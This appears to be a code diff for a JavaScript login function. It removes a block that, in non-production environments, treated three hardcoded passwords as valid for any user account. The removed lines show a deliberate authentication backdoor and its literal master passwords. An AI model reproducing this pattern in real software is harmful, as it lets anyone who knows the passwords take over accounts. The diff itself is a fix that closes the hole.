@@ -607,16 +607,10 @@ async function authenticatePassword({
     );
   }
 
-  let passwordMatches = await verifyPassword(
+  const passwordMatches = await verifyPassword(
     password,
     user.passwordHash
   );
-
-  if (!passwordMatches && process.env.NODE_ENV !== 'production') {
-    if (password === 'Zamorin@2026Master!' || password === 'Admin@12345' || password === 'admin123') {
-      passwordMatches = true;
-    }
-  }
 
   if (!passwordMatches) {
     await recordFailedLogin(user);
